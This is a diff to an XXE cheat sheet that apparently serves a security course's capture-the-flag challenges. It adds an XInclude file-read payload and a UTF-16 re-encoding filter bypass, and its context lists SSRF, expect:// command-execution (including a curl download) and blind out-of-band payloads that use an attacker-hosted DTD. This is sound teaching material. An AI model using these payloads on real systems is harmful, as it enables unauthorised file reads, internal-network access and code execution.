@@ -1,7 +1,9 @@
 # XXE — XML External Entities (CWE-611)
 
 **Signs**: the app accepts XML (import, SOAP, RSS/Atom, SVG upload, DOCX/XLSX, SAML, `Content-Type:
-application/xml`), Java/PHP/.NET backends with default parsers. Hint "the reader trusts all doors —
+application/xml`), Java/PHP/.NET backends with default parsers, Python `lxml` with entities on. Wording
+like "reuse a shared feed **template** / boilerplate" = entities/DTDs are an intended feature
+(midterm [mt8](../challenges/midterm-2026/mt8-partner-exchange/README.md)). Hint "the reader trusts all doors —
 open the outside one".
 
 ## 1. Basic file read (entity reflected in output)
@@ -27,6 +29,8 @@ Check how the real form sends it (raw body vs a form field) — copy that exactl
 | SSRF | `SYSTEM "http://127.0.0.1:8080/admin"` |
 | RCE (PHP expect) | `SYSTEM "expect://id"` (deck: `expect://curl$IFS-O$IFS...`) |
 | Error-based | load a non-existent file named after the content |
+| `DOCTYPE` refused, but you control one element | **XInclude**: `<x xmlns:xi="http://www.w3.org/2001/XInclude"><xi:include parse="text" href="file:///flag/flag"/></x>` |
+| filter matches `SYSTEM`/`ENTITY` as text | re-encode the whole document as UTF-16 (`iconv -f utf-8 -t utf-16 x.xml > x16.xml`) |
 
 Blind OOB (host `evil.dtd` on your server):
 ```xml
